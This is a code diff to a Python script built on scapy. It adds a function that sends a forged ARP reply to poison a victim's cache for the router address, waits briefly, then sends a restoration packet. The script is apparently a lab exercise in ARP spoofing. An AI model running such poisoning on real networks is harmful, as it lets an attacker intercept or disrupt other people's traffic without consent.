@@ -1,3 +1,4 @@
+import time
 from scapy.all import conf, get_if_addr, get_if_hwaddr, Ether, ARP, srp, sendp
 
 
@@ -106,6 +107,36 @@ def build_restoration_reply(router_ip, victim_ip, router_mac, interface=None):
         )
     )
     return packet
+
+def run_arp_experiment(router_ip, victim_ip, interface=None, duration=2):
+    """
+    Run a short ARP poisoning experiment and attempt restoration
+    afterward, including when interrupted.
+    """
+    if interface is None:
+        interface = conf.iface
+
+    # Discover the legitimate router MAC before poisoning.
+    router_mac = resolve_mac(router_ip, interface)
+
+    if router_mac is None:
+        raise ValueError(f"Could not resolve router MAC for {router_ip}")
+
+    # Prepare both packets before changing the network.
+    poison_packet = build_arp_reply(router_ip, victim_ip, interface)
+    restore_packet = build_restoration_reply(
+        router_ip, victim_ip, router_mac, interface
+    )
+
+    try:
+        send_arp_reply(poison_packet, interface)
+        print("Poisoning packet sent")
+
+        time.sleep(duration)
+
+    finally:
+        send_arp_reply(restore_packet, interface)
+        print("Restoration packet sent")
 
 if __name__ == "__main__":
     print(get_interface_info())
